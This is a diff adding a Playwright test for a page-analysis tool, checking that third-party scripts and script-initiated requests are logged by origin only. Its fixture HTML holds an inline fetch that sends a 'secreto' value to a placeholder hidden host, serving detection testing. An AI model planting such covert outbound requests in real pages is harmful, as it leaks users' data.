@@ -61,6 +61,24 @@ test('el texto de un enlace repetido es el que parece una dirección', async () 
   await contexto.close();
 });
 
+test('se anotan los terceros, también los pedidos por código, y solo su origen', async () => {
+  const contexto = await navegador.newContext();
+  const html = `<script src="https://cdn.tercero.example/ruta/a.js?usuario=1"></script><script src="/propio.js"></script>
+    <script>fetch('https://api.escondido.example/enviar?dato=secreto').catch(() => {});</script>
+    <p>${'palabra '.repeat(8000)}</p><div>Cartel del final</div>`;
+  await contexto.route('**/*', (ruta) => (ruta.request().url() === 'https://sitio.example/'
+    ? ruta.fulfill({ contentType: 'text/html', body: html })
+    : ruta.fulfill({ contentType: 'text/javascript', headers: { 'access-control-allow-origin': '*' }, body: '' })));
+  const pagina = await contexto.newPage();
+  await pagina.goto('https://sitio.example/', { waitUntil: 'networkidle' });
+  const { recursos, texto } = await pagina.evaluate(extraerPagina);
+  const resumen = recursos.map((r) => `${r.tipo} ${r.url}`).sort();
+  assert.deepEqual(resumen, ['pedido https://api.escondido.example/', 'script https://cdn.tercero.example/']);
+  assert.ok(texto.length <= 30000);
+  assert.ok(texto.endsWith('Cartel del final'));
+  await contexto.close();
+});
+
 test('una página enorme se analiza en menos de 3 segundos', async () => {
   const html = `<title>grande</title>${'<div><a href="/x">enlace de ejemplo.com</a><input name="a"><p>texto texto texto</p></div>'.repeat(8000)}`;
   const inicio = performance.now();
